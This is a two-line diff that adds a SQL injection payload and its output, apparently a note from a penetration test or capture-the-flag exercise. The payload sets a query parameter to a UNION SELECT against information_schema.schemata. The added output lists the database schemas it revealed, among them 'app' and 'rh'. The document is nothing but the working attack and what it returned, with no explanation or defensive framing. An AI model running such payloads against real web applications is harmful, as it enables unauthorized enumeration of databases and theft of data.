@@ -1,0 +1,2 @@
+q = zzz' UNION SELECT schema_name,'' FROM information_schema.schemata -- 
+    NomDescription           information_schema           performance_schema           app           rh 
